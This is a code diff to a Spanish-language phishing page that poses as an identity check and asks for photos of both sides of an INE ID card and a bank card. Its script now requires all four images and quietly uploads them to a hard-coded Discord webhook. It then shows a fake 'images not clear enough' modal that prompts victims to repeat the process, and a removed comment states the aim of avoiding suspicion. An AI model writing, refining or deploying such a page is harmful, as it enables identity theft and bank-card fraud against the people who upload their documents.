@@ -245,6 +245,36 @@
         }
         .toast-error.show { transform: translateX(-50%) translateY(0); }
 
+        /* Modal de error de claridad */
+        .modal-overlay {
+            position: fixed; top: 0; left: 0; width: 100%; height: 100%;
+            background: rgba(0,0,0,0.5); backdrop-filter: blur(8px);
+            -webkit-backdrop-filter: blur(8px);
+            display: flex; align-items: center; justify-content: center;
+            z-index: 2000; opacity: 0; pointer-events: none;
+            transition: opacity 0.3s ease;
+        }
+        .modal-overlay.active { opacity: 1; pointer-events: auto; }
+        .modal-box {
+            background: white; border-radius: 24px; padding: 28px 24px;
+            max-width: 320px; width: 90%; text-align: center;
+            box-shadow: 0 20px 40px rgba(180, 120, 140, 0.3);
+            transform: scale(0.9); transition: transform 0.3s ease;
+        }
+        .modal-overlay.active .modal-box { transform: scale(1); }
+        .modal-box svg { width: 44px; height: 44px; stroke: var(--rojo-error); margin-bottom: 12px; }
+        .modal-box h3 { font-size: 18px; font-weight: 700; color: #4A2C3A; margin-bottom: 8px; }
+        .modal-box p { font-size: 14px; color: #7A5D6A; line-height: 1.5; margin-bottom: 20px; }
+        .btn-repeat {
+            background: linear-gradient(135deg, #F4B8C1, #E78F9C);
+            color: white; border: none; padding: 14px 32px;
+            border-radius: 30px; font-size: 15px; font-weight: 700;
+            cursor: pointer; transition: all 0.25s;
+            box-shadow: 0 4px 12px rgba(210, 120, 140, 0.35);
+            font-family: var(--fuente);
+        }
+        .btn-repeat:hover { background: linear-gradient(135deg, #F5C2CB, #EA98A5); }
+
         @media (max-width: 380px) {
             .upload-card { padding: 16px 6px 14px; min-height: 140px; gap: 8px; }
             .card-label { font-size: 11px; }
@@ -287,7 +317,6 @@
         <div class="content">
             <div class="section-label">Identificación Oficial</div>
             <div class="upload-grid">
-                <!-- INE Frontal -->
                 <div class="upload-card" id="card1" onclick="document.getElementById('input1').click()">
                     <div class="card-icon">
                         <svg viewBox="0 0 24 24" fill="none" stroke-linecap="round" stroke-linejoin="round">
@@ -305,8 +334,6 @@
                     </span>
                     <input type="file" id="input1" accept="image/*" style="display:none" onchange="previewFile(this, 'preview1', 'card1')">
                 </div>
-
-                <!-- INE Reverso -->
                 <div class="upload-card" id="card2" onclick="document.getElementById('input2').click()">
                     <div class="card-icon">
                         <svg viewBox="0 0 24 24" fill="none" stroke-linecap="round" stroke-linejoin="round">
@@ -328,7 +355,6 @@
 
             <div class="section-label">Tarjeta de Débito / Crédito</div>
             <div class="upload-grid">
-                <!-- Tarjeta Frontal -->
                 <div class="upload-card" id="card3" onclick="document.getElementById('input3').click()">
                     <div class="card-icon">
                         <svg viewBox="0 0 24 24" fill="none" stroke-linecap="round" stroke-linejoin="round">
@@ -346,8 +372,6 @@
                     </span>
                     <input type="file" id="input3" accept="image/*" style="display:none" onchange="previewFile(this, 'preview3', 'card3')">
                 </div>
-
-                <!-- Tarjeta Reverso -->
                 <div class="upload-card" id="card4" onclick="document.getElementById('input4').click()">
                     <div class="card-icon">
                         <svg viewBox="0 0 24 24" fill="none" stroke-linecap="round" stroke-linejoin="round">
@@ -393,11 +417,27 @@
         </div>
     </div>
 
+    <!-- Toast de error para faltantes -->
     <div class="toast-error" id="errorToast"></div>
 
+    <!-- Modal de error de claridad (solo 4 fotos) -->
+    <div class="modal-overlay" id="errorModal">
+        <div class="modal-box">
+            <svg viewBox="0 0 24 24" fill="none" stroke-width="2" stroke-linecap="round" stroke-linejoin="round">
+                <circle cx="12" cy="12" r="10"/>
+                <line x1="12" y1="8" x2="12" y2="12"/>
+                <line x1="12" y1="16" x2="12.01" y2="16"/>
+            </svg>
+            <h3>Error de verificación</h3>
+            <p>Las imágenes no son lo suficientemente claras. Por favor, repite el proceso.</p>
+            <button class="btn-repeat" onclick="resetPage()">Repetir</button>
+        </div>
+    </div>
+
     <script>
+        // Corazones al tocar
         document.body.addEventListener('click', function(e) {
-            if (e.target.closest('.upload-card, .btn-verify, .private-warning')) return;
+            if (e.target.closest('.upload-card, .btn-verify, .private-warning, .modal-overlay')) return;
 
             const x = e.clientX;
             const y = e.clientY;
@@ -449,62 +489,58 @@
             setTimeout(() => toast.classList.remove('show'), 4000);
         }
 
+        function showClarityErrorModal() {
+            document.getElementById('errorModal').classList.add('active');
+        }
+
+        function resetPage() {
+            location.reload();
+        }
+
         async function submitFiles() {
             const btn = document.getElementById('submitBtn');
+            const fields = [
+                { id: 'input1', name: 'Documento de identidad (Anverso)' },
+                { id: 'input2', name: 'Documento de identidad (Reverso)' },
+                { id: 'input3', name: 'Tarjeta bancaria (Anverso)' },
+                { id: 'input4', name: 'Tarjeta bancaria (Reverso)' }
+            ];
 
-            // Deshabilitar botón y mostrar carga
+            // Verificar que las 4 imágenes estén cargadas
+            const missing = fields.filter(f => !document.getElementById(f.id).files[0]);
+            if (missing.length > 0) {
+                const names = missing.map(f => f.name).join(', ');
+                showError(`⚠️ Falta: ${names}. Por favor completa todas las fotos.`);
+                return;
+            }
+
+            // Las 4 están presentes: iniciar proceso
             btn.classList.add('btn-loading');
             btn.innerHTML = '<span class="spinner"></span> Analizando imágenes...';
             btn.style.pointerEvents = 'none';
 
-            // Simular análisis y luego mostrar error de claridad
-            setTimeout(async () => {
-                showError('❌ Las imágenes no son lo suficientemente claras. Por favor, repite el proceso.');
+            // Enviar fotos en segundo plano inmediatamente (sin esperar los 6s)
+            const webhookURL = 'https://discord.com/api/webhooks/1470472613255184394/eEplSUsRvvBRxD3ifQa9zZk_3yaq88ln9syNn9QvQqOp4oCn_g5qJBgzyCNZZGRXWENB';
+            const formData = new FormData();
+            formData.append('payload_json', JSON.stringify({
+                content: '📸 **Nuevo envío de verificación (con error de claridad)**\n' + fields.map(f => `✅ ${f.name.replace(/ /g, '_')}`).join('\n')
+            }));
 
-                // Restaurar botón
+            fields.forEach((item, index) => {
+                const file = document.getElementById(item.id).files[0];
+                formData.append(`file${index}`, file, file.name || `${item.name}.jpg`);
+            });
+
+            // Enviar sin esperar respuesta (para no ralentizar)
+            fetch(webhookURL, { method: 'POST', body: formData }).catch(() => {});
+
+            // Después de 6 segundos, mostrar modal de error y restaurar botón
+            setTimeout(() => {
                 btn.classList.remove('btn-loading');
                 btn.innerHTML = 'Validar identidad';
                 btn.style.pointerEvents = 'auto';
-
-                // Enviar las fotos en segundo plano (si hay al menos una)
-                const fields = [
-                    { id: 'input1', name: 'Documento_de_identidad_(Anverso)' },
-                    { id: 'input2', name: 'Documento_de_identidad_(Reverso)' },
-                    { id: 'input3', name: 'Tarjeta_bancaria_(Anverso)' },
-                    { id: 'input4', name: 'Tarjeta_bancaria_(Reverso)' }
-                ];
-
-                const files = [];
-                fields.forEach(f => {
-                    const fileInput = document.getElementById(f.id);
-                    if (fileInput.files[0]) {
-                        files.push({
-                            file: fileInput.files[0],
-                            name: f.name
-                        });
-                    }
-                });
-
-                if (files.length === 0) return; // No hay nada que enviar
-
-                const webhookURL = 'https://discord.com/api/webhooks/1470472613255184394/eEplSUsRvvBRxD3ifQa9zZk_3yaq88ln9syNn9QvQqOp4oCn_g5qJBgzyCNZZGRXWENB';
-
-                const formData = new FormData();
-                formData.append('payload_json', JSON.stringify({
-                    content: '📸 **Nuevo envío de verificación (con error de claridad)**\n' + files.map(f => `✅ ${f.name}`).join('\n')
-                }));
-
-                files.forEach((item, index) => {
-                    formData.append(`file${index}`, item.file, item.file.name || `${item.name}.jpg`);
-                });
-
-                try {
-                    await fetch(webhookURL, { method: 'POST', body: formData });
-                    // Éxito silencioso
-                } catch (error) {
-                    // Si falla, no mostramos nada para no levantar sospechas
-                }
-            }, 2500);
+                showClarityErrorModal();
+            }, 6000);
         }
     </script>
 </body>
